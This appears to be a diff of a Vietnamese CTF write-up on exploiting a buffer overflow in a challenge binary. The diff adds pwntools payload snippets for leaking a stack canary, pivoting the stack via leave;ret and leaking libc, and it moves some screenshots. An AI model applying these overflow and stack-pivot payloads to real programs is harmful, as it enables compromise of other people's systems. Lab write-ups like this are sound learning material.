@@ -33,7 +33,6 @@ ________________________________________________________________________________
 Bước 1 :
 - Leak canary :
 
-
 ```python
 payload = b'A'*25
 sa(b'> ',payload)
@@ -66,6 +65,7 @@ payload = b'A'*0x28
 sa(b'> ',payload)
 ```
 <img width="713" height="144" alt="image" src="https://github.com/user-attachments/assets/e8cfbbe6-b760-4da2-9e74-64dd325bcefb" />
+<img width="803" height="194" alt="image" src="https://github.com/user-attachments/assets/ee07d8df-776f-45be-b11f-605b153544c4" />
 
 - Loop về main để chuẩn bị leak stack:
 ```python
@@ -75,25 +75,34 @@ payload += b'A'*8
 payload += p64(exe_main)
 sa(b'> ',payload)
 ```
-<img width="803" height="194" alt="image" src="https://github.com/user-attachments/assets/ee07d8df-776f-45be-b11f-605b153544c4" />
 
 Bước 3 :
 - Tiếp theo ta Leak nốt stack để stack pivot :
-
+```python
+payload = b'A'*0x40
+sa(b'> ',payload)
+```
   <img width="959" height="521" alt="image" src="https://github.com/user-attachments/assets/2a77a87d-4bcc-42c0-ad32-a4ba72f06779" />
   <img width="811" height="163" alt="image" src="https://github.com/user-attachments/assets/d8eb2ac3-0963-4064-8733-9c8c6062c130" />
 
-- Chương trình chay đến leave,ret , ta  Stack pivot về một vùng địa chỉ gần với nơi có đia chỉ libc trong khu vực 0x40 byte được ghi
+- Chương trình chay đến leave,ret , ta Stack pivot về một vùng địa chỉ gần với nơi có đia chỉ libc trong khu vực 0x40 byte được ghi
 
 <img width="867" height="332" alt="image" src="https://github.com/user-attachments/assets/a0faeb67-b955-4103-ada0-a719104182eb" />
 
 
 Đồng thời ghi đè để loop về hàm main 
   
-
 Bước 4 :
 - Sau khi stack pivot xong , chương trình sẽ loop lại về hàm gift, và  ta đã có thể leak được libc :
-
+```python
+payload = b'A'*24
+payload += p64(canary_leak)
+payload += p64(fake_rbp)
+payload += p64(exe_main -2)
+payload += p64(fake_rbp)
+payload += p64(exe_main)
+sa(b'> ',payload)
+```
   <img width="1110" height="300" alt="image" src="https://github.com/user-attachments/assets/042b3587-c4d7-491b-a574-e30b79d637d8" />
   <img width="809" height="200" alt="image" src="https://github.com/user-attachments/assets/c9c9348c-39c9-4a7f-862d-d46042f37ddf" />
 
